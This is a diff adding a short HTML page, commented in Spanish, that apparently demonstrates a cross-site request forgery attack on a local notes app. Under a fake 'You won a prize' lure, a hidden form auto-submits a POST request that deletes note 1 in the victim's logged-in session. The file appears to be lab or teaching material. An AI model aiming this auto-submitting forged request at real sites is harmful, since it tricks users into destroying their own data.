@@ -1,0 +1,15 @@
+<!-- ataques/atacante.html -->
+<!-- Abrir en el mismo navegador donde la víctima tiene sesión -->
+<html>
+
+<body>
+    <h1>Ganaste un premio. Haz clic aquí.</h1>
+    <form id="csrf-attack" method="POST" action="http://localhost:8000/notas/eliminar.php">
+        <input type="hidden" name="id" value="1">
+    </form>
+    <script>
+        document.getElementById("csrf-attack").submit();
+    </script>
+</body>
+
+</html>
